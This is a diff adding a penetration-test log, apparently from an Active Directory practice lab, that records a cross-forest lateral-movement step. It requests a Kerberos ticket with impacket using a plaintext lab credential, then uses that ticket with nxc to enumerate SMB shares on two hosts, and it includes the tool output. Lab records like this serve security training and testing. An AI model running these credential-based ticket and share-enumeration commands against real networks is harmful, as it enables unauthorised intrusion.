@@ -1,0 +1,22 @@
+# 2026-06-27T10:15:55-10:00
+# phase: 4.4_lateral-movement
+# tag:   05_cross-forest-kerberos
+# command: cd /tmp && impacket-getTGT north.sevenkingdoms.local/brandon.stark:iseedeadpeople -dc-ip 192.168.56.11 && KRB5CCNAME=/tmp/brandon.stark.ccache nxc smb meereen.essos.local braavos.essos.local --use-kcache -k --shares
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Saving ticket in brandon.stark.ccache
+SMB                      meereen.essos.local 445    MEEREEN          [*] Windows Server 2016 Standard Evaluation 14393 x64 (name:MEEREEN) (domain:essos.local) (signing:True) (SMBv1:True) (Null Auth:True)
+SMB                      braavos.essos.local 445    BRAAVOS          [*] Windows Server 2016 Standard Evaluation 14393 x64 (name:BRAAVOS) (domain:essos.local) (signing:False) (SMBv1:True)
+SMB                      meereen.essos.local 445    MEEREEN          [+] NORTH.SEVENKINGDOMS.LOCAL\brandon.stark from ccache
+SMB                      braavos.essos.local 445    BRAAVOS          [-] NORTH.SEVENKINGDOMS.LOCAL\ from ccache STATUS_MORE_PROCESSING_REQUIRED
+SMB                      braavos.essos.local 445    BRAAVOS          [-] Error enumerating shares: Error occurs while reading from remote(104)
+SMB                      meereen.essos.local 445    MEEREEN          [*] Enumerated shares
+SMB                      meereen.essos.local 445    MEEREEN          Share           Permissions     Remark
+SMB                      meereen.essos.local 445    MEEREEN          -----           -----------     ------
+SMB                      meereen.essos.local 445    MEEREEN          ADMIN$                          Remote Admin
+SMB                      meereen.essos.local 445    MEEREEN          C$                              Default share
+SMB                      meereen.essos.local 445    MEEREEN          IPC$            READ            Remote IPC
+SMB                      meereen.essos.local 445    MEEREEN          NETLOGON        READ            Logon server share
+SMB                      meereen.essos.local 445    MEEREEN          SYSVOL          READ            Logon server share
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
